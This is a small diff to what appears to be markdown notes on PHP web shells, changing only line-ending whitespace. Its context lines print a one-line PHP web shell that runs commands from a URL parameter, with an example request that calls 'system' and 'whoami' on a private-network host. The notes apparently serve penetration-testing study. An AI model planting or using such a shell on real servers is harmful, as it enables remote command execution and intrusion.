@@ -5,7 +5,7 @@
 ### Examples
 `<?php system($_GET['var']);?>`  
 Sets up a PHP shell  
-`http://192.168.190.130/systemphp.php?1=system&2=whoami`
+`http://192.168.190.130/systemphp.php?1=system&2=whoami`  
 To send parameters through URL  
 
 ### Important Flags
